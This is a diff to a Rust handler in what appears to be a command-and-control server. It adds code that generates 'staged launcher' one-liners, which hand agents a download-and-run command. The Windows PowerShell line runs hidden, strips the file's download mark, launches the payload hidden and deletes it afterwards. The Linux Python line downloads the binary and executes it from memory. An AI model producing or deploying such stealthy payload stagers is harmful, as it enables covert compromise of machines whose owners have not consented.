@@ -495,17 +495,37 @@ async fn create_enrollment(
                 .gateway_port
                 .load(std::sync::atomic::Ordering::Relaxed);
             let binary = if cfg!(windows) { "c2-agent.exe" } else { "c2-agent" };
+            let gateway = format!("{host}:{port}");
+            let pubkey = state.noise_keys.public_hex();
             let command = format!(
-                "{binary} --gateway {host}:{port} --enroll {token} --server-pubkey {}",
-                state.noise_keys.public_hex()
+                "{binary} --gateway {gateway} --enroll {token} --server-pubkey {pubkey}"
+            );
+            let http_port = state
+                .gateway_config
+                .lock()
+                .expect("gateway config")
+                .as_ref()
+                .map(|config| config.http_port)
+                .unwrap_or(8080);
+            // The enrollment token doubles as the download credential for
+            // the staged launchers below.
+            let stage = format!("http://{host}:{http_port}/stage/{token}");
+            let windows = format!(
+                "powershell -nop -w hidden -c \"$u='{stage}';$d=Join-Path $env:TEMP ('c'+[guid]::NewGuid().ToString('N')+'.exe');Invoke-WebRequest $u -OutFile $d -UseBasicParsing;Unblock-File -LiteralPath $d;Start-Process -FilePath $d -ArgumentList '--gateway','{gateway}','--enroll','{token}','--server-pubkey','{pubkey}','--self-delete' -WorkingDirectory $env:TEMP -WindowStyle Hidden\""
+            );
+            let linux = format!(
+                "python3 -c \"import os,urllib.request;d=urllib.request.urlopen('{stage}').read();fd=os.memfd_create('c2');os.write(fd,d);os.fexecve(fd,['c2-agent','--gateway','{gateway}','--enroll','{token}','--server-pubkey','{pubkey}'],os.environ)\""
             );
             Json(json!({
                 "token": token,
                 "ttl": ttl,
                 "uses": uses,
-                "gateway": format!("{host}:{port}"),
-                "serverPubkey": state.noise_keys.public_hex(),
+                "gateway": gateway,
+                "serverPubkey": pubkey,
                 "command": command,
+                "stageUrl": stage,
+                "bootstrapWindows": windows,
+                "bootstrapLinux": linux,
             }))
             .into_response()
         }
